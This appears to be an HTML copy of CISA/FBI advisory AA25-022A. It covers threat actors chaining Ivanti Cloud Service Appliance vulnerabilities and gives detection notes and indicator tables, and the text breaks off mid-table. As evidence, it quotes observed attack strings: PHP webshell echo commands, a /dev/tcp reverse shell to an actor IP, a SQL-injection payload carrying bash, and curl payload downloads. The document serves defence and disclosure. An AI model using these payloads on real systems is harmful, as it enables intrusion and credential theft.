@@ -1,0 +1,1567 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Threat Actors Chained Vulnerabilities in Ivanti Cloud Service Applications | CISA</title>
+</head>
+<body>
+<main>
+
+<div>
+<a href="#main">Skip to main content</a>
+</div>
+
+<div>
+<div>
+
+<div></div>
+
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div><a href="/"><img/><img/></a></div></div>
+</div>
+</div>
+</div>
+</div>
+</div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div><a href="/"><img/></a></div></div>
+</div>
+</div>
+</div>
+</div>
+</div>
+<div>
+<div>
+<p>Search</p>
+</div>
+<div>
+
+<div> </div>
+</div>
+</div>
+<button>Menu</button>
+</div>
+</div>
+</div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div><p><center><img/></center></p></div></div>
+</div>
+</div>
+</div>
+</div>
+</div>
+
+<div>
+<div>
+<div>
+
+<div>
+<div>
+<div>
+<span>Share:</span>
+<div><link/></div>
+<div>
+<a href="https://www.facebook.com/sharer/sharer.php?u=https://www.cisa.gov/news-events/cybersecurity-advisories/aa25-022a&amp;title=Threat%20Actors%20Chained%20Vulnerabilities%20in%20Ivanti%20Cloud%20Service%20Applications">
+
+<span>
+    Opens in a new window
+  </span>
+</a>
+<a href="https://twitter.com/intent/tweet?text=Threat%20Actors%20Chained%20Vulnerabilities%20in%20Ivanti%20Cloud%20Service%20Applications+https://www.cisa.gov/news-events/cybersecurity-advisories/aa25-022a">
+
+<span>
+    Opens in a new window
+  </span>
+</a>
+<a href="https://www.linkedin.com/sharing/share-offsite/?url=https://www.cisa.gov/news-events/cybersecurity-advisories/aa25-022a">
+
+<span>
+    Opens in a new window
+  </span>
+</a>
+<a href="mailto:?subject=Threat%20Actors%20Chained%20Vulnerabilities%20in%20Ivanti%20Cloud%20Service%20Applications&amp;body=https://www.cisa.gov/news-events/cybersecurity-advisories/aa25-022a">
+
+</a>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+<main>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>
+<div>Cybersecurity Advisory</div>
+<h1>
+<span>Threat Actors Chained Vulnerabilities in Ivanti Cloud Service Applications</span>
+</h1>
+<div>
+<div>
+<div>Last Revised</div><div><time>January 31, 2025</time></div></div>
+<div>
+<div>Alert Code</div><div>AA25-022A</div></div>
+</div>
+<div>
+<div>
+								Related topics:
+							</div>
+<div>
+<a href="/topics/cybersecurity-best-practices/organizations-and-cyber-safety">Organizations and Cyber Safety</a>
+										,
+																																																							<a href="/topics/cyber-threats-and-response">Cyber Threats and Response</a>
+										,
+																																																							<a href="/topics/cyber-threats-and-response/incident-response">Incident Response</a>
+</div>
+</div>
+</div>
+<div></div>
+</div>
+</div>
+</div>
+</div>
+</div>
+<div>
+<div>
+<div>
+<div>
+<p><strong>Note: </strong>The CVEs in this advisory are unrelated to vulnerabilities (CVE-2025-0282 and CVE-2025-0283) in Ivanti’s Connect Secure, Policy Secure and ZTA Gateways. For more information on mitigating CVE -2025-0282 and CVE-2025-0283, see <a href="https://www.cisa.gov/news-events/alerts/2025/01/08/ivanti-releases-security-updates-connect-secure-policy-secure-and-zta-gateways">Ivanti Releases Security Updates for Connect Secure, Policy Secure, and ZTA Gateways</a>.</p>
+<h2><strong>Summary</strong></h2>
+<p>The Cybersecurity and Infrastructure Security Agency (CISA) and Federal Bureau of Investigation (FBI) are releasing this joint Cybersecurity Advisory in response to exploitation in September 2024 of vulnerabilities in Ivanti Cloud Service Appliances (CSA): <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-8963">CVE-2024-8963</a>, an administrative bypass vulnerability; <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-9379">CVE-2024-9379</a>, a SQL injection vulnerability; and <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-8190">CVE-2024-8190</a> and <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-9380">CVE-2024-9380</a>, remote code execution vulnerabilities.</p>
+<p>According to CISA and trusted third-party incident response data, threat actors chained the listed vulnerabilities to gain initial access, conduct remote code execution (RCE), obtain credentials, and implant webshells on victim networks. The actors’ primary exploit paths were two vulnerability chains. One exploit chain leveraged CVE-2024-8963 in conjunction with CVE-2024-8190 and CVE-2024-9380 and the other exploited CVE-2024-8963 and CVE-2024-9379. In one confirmed compromise, the actors moved laterally to two servers.</p>
+<p>All four vulnerabilities affect Ivanti CSA version 4.6x versions before 519, and two of the vulnerabilities (CVE-2024-9379 and CVE-2024-9380) affect CSA versions 5.0.1 and below; according to Ivanti, these CVEs have not been exploited in version 5.0.[<a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-Cloud-Services-Appliance-CVE-2024-9379-CVE-2024-9380-CVE-2024-9381?language=en_US">1</a>]</p>
+<p>Ivanti CSA 4.6 is End-of-Life (EOL) and no longer receives patches or third-party libraries. CISA and FBI strongly encourage network administrators to upgrade to the latest supported version of Ivanti CSA. Network defenders are encouraged to hunt for malicious activity on their networks using the detection methods and indicators of compromise (IOCs) within this advisory. Credentials and sensitive data stored within the affected Ivanti appliances should be considered compromised. Organizations should collect and analyze logs and artifacts for malicious activity and apply the incident response recommendations within this advisory.</p>
+<p>Download the PDF version of this report:</p>
+<div>
+<div>
+<a href="/sites/default/files/2026-08/aa25-022a-threat-actors-chained-vulnerabilities-in-ivanti-cloud-service-applications_2.pdf">AA25-022A Threat Actors Chained Vulnerabilities in Ivanti Cloud Service Applications</a>
+<span>(PDF,       1,023.46 KB
+  )</span>
+</div>
+</div>
+<p>For a downloadable copy of IOCs, see:</p>
+<div>
+<div>
+<a href="/sites/default/files/2025-01/AA25-022A.stix__1.xml">AA25-022A STIX XML</a>
+<span>(XML,       102.32 KB
+  )</span>
+</div>
+</div>
+<div>
+<div>
+<a href="/sites/default/files/2025-01/AA25-022A-Threat-Actors-Chain-Vulnerabilities-In-Ivanti-Cloud-Service-Applications.stix__1.json">AA25-022A STIX JSON</a>
+<span>(JSON,       74.72 KB
+  )</span>
+</div>
+</div>
+<h2><strong>Technical Details</strong></h2>
+<p><strong>Note:</strong> This advisory uses the <a href="https://attack.mitre.org/versions/v16/matrices/enterprise/">MITRE ATT&amp;CK<sup>®</sup> Matrix for Enterprise</a> framework, version 16. See the <strong>MITRE ATT&amp;CK Tactics and Techniques</strong> section of this advisory for a table of the threat actors’ activity mapped to MITRE ATT&amp;CK tactics and techniques.</p>
+<p>In September 2024, Ivanti released two Security Advisories disclosing exploitation of CVE-2024-8190 and CVE-2024-8963.[<a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-Cloud-Service-Appliance-CSA-CVE-2024-8190?language=en_US">2</a>][<a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-4-6-Cloud-Services-Appliance-CVE-2024-8963?language=en_US">3</a>] In October 2024, Ivanti released another advisory disclosing exploitation of CVE-2024-9379 and CVE-2024-9380.[<a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-Cloud-Services-Appliance-CVE-2024-9379-CVE-2024-9380-CVE-2024-9381?language=en_US">1</a>]</p>
+<ul>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2024-8963">CVE-2024-8963</a> [<a href="https://cwe.mitre.org/data/definitions/22.html">CWE-22: Path Traversal</a>] is an administrate bypass vulnerability that allows threat actors to remotely access restricted features within the appliance. When used in conjunction with CVE-2024-8190 [<a href="https://cwe.mitre.org/data/definitions/78.html">CWE-78: OS Command Injection</a>], threat actors can remotely authenticate into a victims’ network and execute arbitrary commands on the appliance [<a href="https://attack.mitre.org/versions/v16/techniques/T1219/">T1219</a>].[<a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-Cloud-Service-Appliance-CSA-CVE-2024-8190?language=en_US">2</a>][<a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-4-6-Cloud-Services-Appliance-CVE-2024-8963?language=en_US">3</a>]</li>
+<li>CVE-2024-9379 [<a href="https://cwe.mitre.org/data/definitions/89.html">CWE-89: SQL Injection</a>] allows a remote authenticated attacker with admin privileges to run arbitrary SQL statements.[<a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-Cloud-Services-Appliance-CVE-2024-9379-CVE-2024-9380-CVE-2024-9381?language=en_US">1</a>]</li>
+<li>CVE-2024-9380 [<a href="https://cwe.mitre.org/data/definitions/77.html">CWE-77: Command Injection</a>] allows a remote authenticated attacker with admin privileges to obtain RCE.[<a href="https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-Cloud-Services-Appliance-CVE-2024-9379-CVE-2024-9380-CVE-2024-9381?language=en_US">1</a>]</li>
+</ul>
+<p>According to Ivanti’s advisories and industry reporting, these vulnerabilities were exploited as zero days.[<a href="https://www.fortinet.com/blog/threat-research/burning-zero-days-suspected-nation-state-adversary-targets-ivanti-csa">4</a>] Based on evidence of active exploitation, CISA added CVE-2024-8963, CVE-2024-8190, CVE-2024-9379, and CVE-2024-9380 to its <a href="https://www.cisa.gov/known-exploited-vulnerabilities-catalog">Known Exploited Vulnerabilities (KEV) Catalog</a>.</p>
+<p>According to CISA and trusted third-party incident response data, threat actors chained the above listed vulnerabilities to gain initial access, conduct RCE, obtain credentials, and implant webshells on victim networks. The primary exploit paths included two vulnerability chains. One exploit chain leveraged CVE-2024-8963 in conjunction with CVE-2024-8190 and CVE-2024-9380. The other chain exploited CVE-2024-8963 and CVE-2024-9379. After exploitation, the actors moved laterally in one victim—other victims had no follow-on activity because they identified anomalous activity and implemented mitigation measures.</p>
+<h3>Exploit Chain 1</h3>
+<p>The threat actors leveraged CVE-2024-8963 in conjunction with remote code execution vulnerabilities, CVE-2024-8190 and CVE-2024-9380. Acting as a <code>nobody</code> user [<a href="https://attack.mitre.org/versions/v16/techniques/T1564/002/">T1564.002</a>], the threat actors first sent a <code>GET</code> request to <code>datetime.php</code> to acquire session and cross-site request forgery (CSRF) tokens using <code>GET /client/index.php%3F.php/gsb/datetime[.]php</code> [<a href="https://attack.mitre.org/versions/v16/techniques/T1071/001/">T1071.001</a>]. They followed this in quick succession with a <code>POST</code> request to the same endpoint, using the <code>TIMEZONE</code> input field to manipulate the <code>setSystemTimeZone</code> function and execute code. In some confirmed compromises, the actors used this method to run base64-encoded Python scripts that harvested encrypted admin credentials from the database [<a href="https://attack.mitre.org/versions/v16/techniques/T1552/001/">T1552.001</a>]. <strong>Note:</strong> The actors used multiple script variations. See <strong>Appendix A</strong> for examples of encoded and decoded scripts.</p>
+<p>In some cases, the threat actors exfiltrated the encrypted admin credentials then decrypted them offline [<a href="https://attack.mitre.org/versions/v16/tactics/TA0010/">TA0010</a>]. In other cases, the threat actors leveraged an executable matching the regular expression <code>php\w{6}</code> located in the /tmp directory to decrypt the credentials prior to exfiltration—this tool was unrecoverable.</p>
+<p>After obtaining credentials, the actors logged in and exploited CVE-2024-9380 to execute commands from a higher privileged account. The actors successfully sent a <code>GET</code> request to <code>/gsb/reports[.]php</code>. They immediately followed this with a <code>POST</code> request using the <code>TW_ID</code> input field to execute code to implant webshells for persistence [<a href="https://attack.mitre.org/versions/v16/techniques/T1505/003/">T1505.003</a>].</p>
+<p>In one confirmed compromise, the threat actors tried to create webshells using two different paths:</p>
+<ul>
+<li><code>echo "&lt;?php system(@</code><br/><code>\$_REQUEST['a']);"&gt;/opt/ivanti/csa/broker/webroot/client/help.php</code></li>
+<li><code>echo "&lt;?php system('/bin/sudo '. @</code><br/><code>\$_REQUEST['a']);" &gt; /opt/landesk/broker/webroot/gsb/help.php</code></li>
+</ul>
+<p>In the same compromise, the actors used the exploit to execute the following script to create a reverse Transmission Control Protocol command and control (C2) channel: <code>bash -i &gt;&amp;/dev/tcp/107.173.89[.]16/8000 0&gt;&amp;1</code>.</p>
+<p>In another compromise, the threat actors maintained their presence on the victim’s system for a longer amount of time. The threat actors used <code>sudo</code> commands to disable the vulnerability in <code>DateTimeTab.php</code>, modify and remove webshells, and remove evidence of exploitation [<a href="https://attack.mitre.org/versions/v16/techniques/T1548/003/">T1548.003</a>]. See <strong>Appendix B</strong> for the list of <code>sudo</code> commands used.</p>
+<h4><strong>Lateral Movement</strong></h4>
+<p>In one case, there was evidence of lateral movement after the threat actors gained access and established a foothold through this exploit chain. It is suspected that the threat actors gained access into a Jenkins server running a vulnerable, outdated version [<a href="https://attack.mitre.org/versions/v16/techniques/T1068/">T1068</a>]. Logs on the Jenkins machine showed that a command in the bash history contained credentials to the postgres server. The threat actors then attempted to log into the Virtual Private Network (VPN) server but were unsuccessful. Prior to moving laterally, the actors likely performed discovery on the CSA device using Obelisk and GoGo to scan for vulnerabilities [<a href="https://attack.mitre.org/versions/v16/techniques/T1595/002/">T1595.002</a>].</p>
+<h3>Exploit Chain 2</h3>
+<p>In one confirmed compromise, the actors used a similar exploit chain, exploiting CVE-2024-8963 in conjunction with CVE-2024-9379, using <code>GET /client/index.php%3f.php/gsb/broker.php</code> for initial access.</p>
+<p>After the threat actors gained initial access, they attempted to exploit CVE-2024-9379 to create a webshell to gain persistent access. They executed <code>GET</code> and <code>POST</code> requests in quick succession to <code>/client/index.php%3F.php/gsb/broker.php</code>. In the <code>POST</code> body, threat actors entered the following string in the lockout attempts input box: <code>LOCKOUTATTEMPTS = 1 ;INSERT INTO user_info(username, accessed, attempts) VALUES ('''echo -n TnNhV1Z1ZEM5b1pXeHdMbk&gt;&gt;/.k''', NOW(), 10)</code>. The first portion of the command (LOCKOUTATTEMPTS=1) fit the format of the application and was properly handled by the application. However, the second portion of the command, a SQL injection [<a href="https://attack.mitre.org/versions/v16/techniques/T1190/">T1190</a>], was not properly handled by the application. Regardless, the application processed both commands, allowing the threat actors to insert a user into the <code>user_info</code> table.</p>
+<p>After inserting valid bash code as a user in the <code>user_info</code> table, the threat actors attempted to login as the user. The authoring agencies believe the threat actors knew this login would fail but were attempting to coerce the application into handling the bash code improperly. In this attempt, the application did not evaluate the validity of the login, but instead ran <code>echo -n TnNhV1Z1ZEM5b1pXeHdMbk&gt;&gt;./k</code> as if it were code. The threat actors repeated the process of echo commands until they built a valid web shell [<a href="https://attack.mitre.org/versions/v16/techniques/T1059/">T1059</a>]. However, there were no observations that the threat actors were successful.</p>
+<h3>Detection of Activity</h3>
+<p>According to incident response data from three victim organizations, the actors were unsuccessful with follow-on activity due to the organizations’ rapid detection of the malicious activity. To remediate exploitation, all three organizations replaced the virtual machines with clean and upgraded versions.</p>
+<h4><strong>Victim Organization 1</strong></h4>
+<p>The first organization detected malicious activity early in the exploitation. A system administrator detected the anomalous creation of user accounts. After investigation, the organization remediated the incident. While it is likely admin credentials were exfiltrated, there were no signs of lateral movement.</p>
+<h4><strong>Victim Organization 2</strong></h4>
+<p>This organization had an endpoint protection platform (EPP) installed on their system that alerted when the threat actors executed base64 encoded script to create webshells. There were no indications of webshells successfully being created or of lateral movement.</p>
+<h4><strong>Victim Organization 3</strong></h4>
+<p>This organization leveraged the IOC findings from the other two victim sites to quickly detect malicious activity. This threat activity included the download and deployment of Obelisk and GoGo Scanner, which generated a large number of logs. The organization used these logs to identify anomalous activity.</p>
+<h2><strong>Indicators of Compromise</strong></h2>
+<p>See <strong>Table 1</strong> through <strong>Table 3</strong> for IOCs related to the threat actors’ exploitation of CVE-2024-8963, CVE-2024-8190, CVE-2024-9379, and CVE-2024-9380 in Ivanti CSA.</p>
+<p><strong>Disclaimer:</strong> Some IP addresses in this cybersecurity advisory may be associated with legitimate activity. Organizations are encouraged to investigate the activity around these IP addresses prior to taking action, such as blocking. Activity should not be attributed as malicious without analytical evidence to support they are used at the direction of, or controlled by, threat actors.</p>
+<div>
+<table>
+<caption><em>Table 1: IP Address Used for Credential Theft, September 2024</em></caption>
+<thead>
+<tr>
+<th>File Name</th>
+<th>IP Address</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>"/client/index.php%3f.php/gsb/datetime.php</td>
+<td>142.171.217[.]195</td>
+<td>/var/log/messages</td>
+</tr>
+<tr>
+<td>"/client/index.php%3f.php/gsb/datetime.php</td>
+<td>154.64.226[.]166</td>
+<td>/var/log/messages-20240904.gz</td>
+</tr>
+<tr>
+<td>"/client/index.php%3f.php/gsb/datetime.php</td>
+<td>216.131.75[.]53</td>
+<td> </td>
+</tr>
+<tr>
+<td>"/client/index.php%3f.php/gsb/datetime.php</td>
+<td>23.236.66[.]97</td>
+<td>/var/log/messages-20240905.gz</td>
+</tr>
+<tr>
+<td>"/client/index.php%3f.php/gsb/datetime.php</td>
+<td>38.207.159[.]76</td>
+<td>/var/log/messages-20240906.gz</td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 2: Survey 2, Ivanti CSA Network IOC List, September 2024</em></caption>
+<thead>
+<tr>
+<th>File Name</th>
+<th>IP Address</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td> </td>
+<td>149.154.167[.]41</td>
+<td> </td>
+</tr>
+<tr>
+<td> </td>
+<td>95.161.76[.]100</td>
+<td> </td>
+</tr>
+<tr>
+<td>hxxps://file.io/E50vtqmJP5aa</td>
+<td> </td>
+<td> </td>
+</tr>
+<tr>
+<td>hxxps://file.io/RBKuU8gicWt</td>
+<td> </td>
+<td> </td>
+</tr>
+<tr>
+<td>hxxps://file.io/frdZ9L18R7Nx</td>
+<td> </td>
+<td> </td>
+</tr>
+<tr>
+<td>hxxp://ip.sb</td>
+<td> </td>
+<td> </td>
+</tr>
+<tr>
+<td>
+<p>hxxps://pan.xj.hk/d/</p>
+<p>6401646e701f5f47518ecef48a308a36/redis</p>
+</td>
+<td> </td>
+<td> </td>
+</tr>
+<tr>
+<td> </td>
+<td>142.171.217[.]195</td>
+<td> </td>
+</tr>
+<tr>
+<td> </td>
+<td>108.174.199[.]200</td>
+<td> </td>
+</tr>
+<tr>
+<td> </td>
+<td>206.189.156[.]69</td>
+<td> </td>
+</tr>
+<tr>
+<td> </td>
+<td>108.174.199[.]200/Xa27efd2.tmp</td>
+<td> </td>
+</tr>
+<tr>
+<td> </td>
+<td>142.171.217[.]195</td>
+<td> </td>
+</tr>
+</tbody>
+</table>
+</div>
+<div>
+<table>
+<caption><em>Table 3: Additional IOCs Derived from Incident Response, September 2024</em></caption>
+<thead>
+<tr>
+<th>Type</th>
+<th>IOC</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Ipv4</td>
+<td>107.173.89[.]16</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>38.207.159[.]76</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>142.171.217[.]195</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>154.64.226[.]166</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>156.234.193[.]18</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>216.131.75[.]53</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>205.169.39[.]11</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>23.236.66[.]97</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>149.154.176[.]41</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>95.161.76[.]100</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>142.171.217[.]195</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>108.174.199[.]200</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>206.189.156[.]69</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>142.171.217[.]195</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>67.217.228[.]83</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>203.160.72[.]174</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>142.11.217[.]3</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>104.168.133[.]228</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>64.176.49[.]160</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>45.141.215[.]17</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>142.171.217[.]195</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>98.101.25[.]30</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>216.131.75[.]53</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>134.195.90[.]71</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>23.236.66[.]97</td>
+<td> </td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>a50660fb31df96b3328640fdfbeea755</td>
+<td> </td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>53c5b7d124f13039eb62409e1ec2089d</td>
+<td> </td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>698a752ec1ca43237cb1dc791700afde</td>
+<td> </td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>aa69300617faab4eb39b789ebfeb5abe</td>
+<td> </td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>c2becc553b96ba27d60265d07ec3bd6c</td>
+<td> </td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>cacc30e2a5b2683e19e45dc4f191cebc</td>
+<td>/opt/ivanti/csa/broker/webroot/client/help.php</td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>061e5946c9595e560d64d5a8c65be49e</td>
+<td>/opt/landesk/broker/webroot/gsb/view.php</td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>
+<p>e35cf026057a3729387b7ecfb213ae</p>
+<p>62a611f0f1a418876b11c9df3b56885bed</p>
+</td>
+<td>/tmp/brokerdebug</td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>c7d20ca6fe596009afaeb725fec8635f</td>
+<td>/opt/landesk/broker/webroot/gsb/help.php</td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>F7F81AE880A17975F60E1E0FE1A4048B</td>
+<td>/opt/landesk/broker/webroot/gsb/DateTimeTab.php</td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>86B62FFD33597FD635E01B95F08BB996</td>
+<td>/opt/landesk/broker/webroot/gsb/style.php</td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>DD975310201079CACD4CDE6FACAB8C1D</td>
+<td>/opt/landesk/broker/webroot/client/index.php</td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>1B20E9310CA815F9E2BD366FB94E147F</td>
+<td>
+<p>/sbin/systemd  </p>
+<p>Configuration file at /WpService.conf</p>
+</td>
+</tr>
+<tr>
+<td>Hash</td>
+<td>30f57e14596f1bcad7cc4284d1af4684</td>
+<td>
+<p>/sbin/systemd </p>
+<p>Configuration file at /WpService.conf</p>
+</td>
+</tr>
+<tr>
+<td>URL</td>
+<td>hxxps://file.io/E50vtqmJP5aa</td>
+<td> </td>
+</tr>
+<tr>
+<td>URL</td>
+<td>hxxps://file.io/RBKuU8gicWt</td>
+<td> </td>
+</tr>
+<tr>
+<td>URL</td>
+<td>hxxps://file.io/frdZ9L18R7Nx</td>
+<td> </td>
+</tr>
+<tr>
+<td>URL</td>
+<td>hxxp://ip.sb</td>
+<td> </td>
+</tr>
+<tr>
+<td>URL</td>
+<td>
+<p>hxxps://pan.xj.hk/d/</p>
+<p>6401646e701f5f47518ecef48a308a36/redis</p>
+</td>
+<td> </td>
+</tr>
+<tr>
+<td>URL</td>
+<td>108.174.199.200/Xa27efd2.tmp</td>
+<td> </td>
+</tr>
+<tr>
+<td>URL</td>
+<td>45.33.101.53/log</td>
+<td> </td>
+</tr>
+<tr>
+<td>URL</td>
+<td>45.33.101.53/log2</td>
+<td> </td>
+</tr>
+<tr>
+<td>URL</td>
+<td>cri07nnrg958pkh6qhk0977u8c83jog6t.oast[.]fun</td>
+<td> </td>
+</tr>
+<tr>
+<td>URL</td>
+<td>cri07nnrg958pkh6qhk0yrgy1e76p1od6.oast[.]fun</td>
+<td> </td>
+</tr>
+<tr>
+<td>domain</td>
+<td>gg.oyr2ohrm.eyes[.]sh</td>
+<td> </td>
+</tr>
+<tr>
+<td>domain</td>
+<td>ggg.oyr2ohrm.eyes[.]sh</td>
+<td> </td>
+</tr>
+<tr>
+<td>domain</td>
+<td>gggg.oyr2ohrm.eyes[.]sh</td>
+<td> </td>
+</tr>
+<tr>
+<td>domain</td>
+<td>txt.xj[.]hk</td>
+<td> </td>
+</tr>
+<tr>
+<td>domain</td>
+<td>book.hacktricks[.]xyz</td>
+<td> </td>
+</tr>
+<tr>
+<td>host</td>
+<td>sh -c setsid /dev/shm/redis &amp;</td>
+<td> </td>
+</tr>
+<tr>
+<td>host</td>
+<td>
+<p>sh -c curl -k https://file[.]io/1zqvMYY1dpkk -o</p>
+<p>/dev/shm/redis2</p>
+</td>
+<td> </td>
+</tr>
+<tr>
+<td>host</td>
+<td>sh -c mv /dev/shm/redis2 /dev/shm/redis</td>
+<td> </td>
+</tr>
+<tr>
+<td>host</td>
+<td>sh -c rm /dev/shm/*</td>
+<td> </td>
+</tr>
+<tr>
+<td>host</td>
+<td>rm /dev/shm/PostgreSQL.1014868572 /dev/shm/redis</td>
+<td> </td>
+</tr>
+<tr>
+<td>host</td>
+<td>78cc672218949a9ec87407ad3bcb5db6</td>
+<td>Agent.zip</td>
+</tr>
+<tr>
+<td>host</td>
+<td>d13f71e51b38ffef6b9dc8efbed27615</td>
+<td>Log.log</td>
+</tr>
+<tr>
+<td>host</td>
+<td>d88bfac2b43509abdc70308bef75e2a6</td>
+<td>Log.exe</td>
+</tr>
+<tr>
+<td>host</td>
+<td>R.exe (MD5: 60d5648d35bacf5c7aa713b2a0d267d3)</td>
+<td>R.exe</td>
+</tr>
+<tr>
+<td>host</td>
+<td>ae51c891d2e895b5ca919d14edd42c26</td>
+<td>CAService.exe</td>
+</tr>
+<tr>
+<td>host</td>
+<td>d88bfac2b43509abdc70308bef75e2a6</td>
+<td>Lgfxsys.exe</td>
+</tr>
+<tr>
+<td>host</td>
+<td>f82847bccb621e6822a3947bc9ce9621</td>
+<td>NetlO.cfg</td>
+</tr>
+<tr>
+<td>host</td>
+<td>c894f55c8fa9d92e2dd2c78172cff745</td>
+<td>XboVFyKw.tmp</td>
+</tr>
+<tr>
+<td>host</td>
+<td>MD5: Unknown</td>
+<td>Wi.bat</td>
+</tr>
+<tr>
+<td>host</td>
+<td>MD5: Unknown</td>
+<td>dCUgGXfm.tmp</td>
+</tr>
+<tr>
+<td>host</td>
+<td>MD5: Unknown</td>
+<td>DijZViHC.tmp</td>
+</tr>
+<tr>
+<td>/var/secure log</td>
+<td>nobody : user NOT in sudoers ; TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/ln -sf</td>
+<td> </td>
+</tr>
+<tr>
+<td>/var/secure log</td>
+<td>nobody : user NOT in sudoers ; TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/mv /tmp/php.ini /etc/php.ini</td>
+<td> </td>
+</tr>
+<tr>
+<td>/var/secure log</td>
+<td>nobody : user NOT in sudoers ; TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/sbin/hwclock --localtime --systohc </td>
+<td> </td>
+</tr>
+<tr>
+<td>/var/secure log</td>
+<td>nobody : user NOT in sudoers ; TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/subin/backuptool --fullList</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>142.171.217[.]195</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>107.173.89[.]16</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>192.42.116[.]210</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>82.197.182[.]161</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>154.213.185[.]230</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>216.131.75[.]53</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>23.236.66[.]97</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>208.105.190[.]170</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>136.144.17[.]145</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>136.144.17[.]133</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>216.73.162[.]56</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>104.28.240[.]123</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>163.5.171[.]49</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>89.187.178[.]179</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>163.5.171[.]49</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>203.160.86[.]69</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>185.220.69[.]83</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>185.199.103[.]196</td>
+<td> </td>
+</tr>
+<tr>
+<td>Ipv4</td>
+<td>188.172.229[.]15</td>
